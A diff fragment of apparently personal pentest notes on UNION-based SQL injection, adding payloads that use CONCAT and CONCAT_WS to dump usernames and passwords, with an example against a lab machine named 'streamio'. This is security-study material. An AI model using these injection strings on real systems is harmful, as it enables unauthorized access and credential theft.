@@ -113,9 +113,17 @@ select columnname from dbname.dbo.tablename;
 10' union select 1,username,3,4,5,6 from STREAMIO.dbo.users -- -
 ```
 
-Aside from above, we can also concatenate different column into 1 column, this technique becomes very useful if we encounter case where amongst all of the unioned column, only 1 got displayed back, 
+Aside from above, we can also concatenate different column into 1 column, this technique becomes very useful if we encounter case where amongst all of the unioned column, only 1 got displayed back, in mssql, we use CONCAT() while in mysql, we use CONCAT() or CONCAT_WS()
+```
+CONCAT:
+10' union select CONCAT(id, ':', username, ':', password) FROM users -- -
+CONCAT_WS:
+10' union select CONCAT_WS(':', id, username, password) FROM users -- -
 ```
 
+```
+Actual Example in streamio box:
+10' union select 1,CONCAT(username, ':', password),3,4,5,6 from STREAMIO.dbo.users -- -
 ```
 Reading Files:
 
